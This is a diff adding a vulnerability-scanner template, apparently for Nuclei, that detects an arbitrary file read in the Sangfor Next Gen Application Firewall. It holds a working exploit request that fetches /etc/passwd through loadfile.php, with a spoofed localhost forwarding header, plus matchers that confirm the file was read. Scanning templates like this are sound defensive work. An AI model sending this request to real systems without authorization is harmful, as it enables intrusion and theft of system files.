@@ -1,0 +1,40 @@
+id: sangfor-nextgen-lfi
+name: Sangfor Next Gen Application Firewall - Arbitary File Read
+author: DhiyaneshDk
+severity: high
+description: Sangfor Next Gen Application Firewall is susceptible to Local File Inclusion as it does not validate the file parameter.
+tags:
+- sangfor
+- lfi
+- vuln
+- nuclei
+references:
+- https://labs.watchtowr.com/yet-more-unauth-remote-command-execution-vulns-in-firewalls-sangfor-edition/
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /svpn_html/loadfile.php?file=/etc/./passwd HTTP/1.1
+
+    Host: {{Host}}
+
+    y-forwarded-for: 127.0.0.1
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0)
+  - type: word
+    condition: and
+    part: header
+    words:
+    - filename="passwd"
+    - application/octet-stream
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
